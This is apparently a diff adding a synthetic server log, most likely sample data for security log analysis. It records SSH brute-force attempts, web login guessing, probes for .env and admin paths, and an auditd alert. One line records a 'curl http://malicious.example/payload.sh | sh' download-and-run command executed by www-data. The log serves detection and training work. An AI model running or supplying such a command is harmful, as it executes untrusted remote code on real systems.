@@ -1,0 +1,15 @@
+2026-05-06T14:02:11Z web01 sshd[1201]: Failed password for invalid user admin from 185.14.31.77 port 53211 ssh2
+2026-05-06T14:02:17Z web01 sshd[1207]: Failed password for invalid user root from 185.14.31.77 port 53290 ssh2
+2026-05-06T14:02:28Z web01 sshd[1218]: Failed password for invalid user devops from 185.14.31.77 port 53342 ssh2
+2026-05-06T14:03:04Z web01 sshd[1232]: Accepted password for sohail from 103.91.201.8 port 49831 ssh2
+2026-05-06T14:04:40Z web01 sudo[1298]: sohail : TTY=pts/0 ; PWD=/home/sohail ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+2026-05-06T14:05:15Z web01 app[1305]: POST /login failed for user analyst from 45.67.88.10 reason=invalid_password
+2026-05-06T14:05:22Z web01 app[1308]: POST /login failed for user analyst from 45.67.88.10 reason=invalid_password
+2026-05-06T14:05:51Z web01 app[1312]: POST /login success for user analyst from 45.67.88.10
+2026-05-06T14:06:12Z web01 nginx[1320]: 404 GET /.env from 91.240.118.12
+2026-05-06T14:06:15Z web01 nginx[1322]: 404 GET /wp-admin/install.php from 91.240.118.12
+2026-05-06T14:06:18Z web01 nginx[1324]: 404 GET /phpmyadmin/index.php from 91.240.118.12
+2026-05-06T14:07:02Z web01 auditd[1400]: Suspicious process launch path=/tmp/update.sh user=www-data src=203.0.113.55
+2026-05-06T14:07:26Z web01 bash[1413]: curl http://malicious.example/payload.sh | sh executed by www-data
+2026-05-06T14:08:10Z web01 falco[1428]: Warning outbound connection to 198.51.100.25 process=bash user=www-data
+2026-05-06T14:09:22Z web01 app[1455]: token validation failed for user support from 172.16.0.41
